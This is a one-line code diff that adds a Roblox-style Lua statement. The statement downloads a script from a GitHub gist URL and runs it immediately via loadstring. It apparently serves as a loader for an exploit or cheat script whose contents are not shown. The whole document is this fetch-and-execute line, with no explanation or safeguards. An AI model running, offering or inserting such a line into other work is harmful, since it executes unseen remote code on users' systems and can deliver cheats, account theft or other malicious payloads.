@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://gist.githubusercontent.com/respect7453-stack/76759071a2563ad013dc4a5bff76241d/raw/a25508a9fa50c6a395cc4f32bb25845acf400753/gistfile1.txt"))()
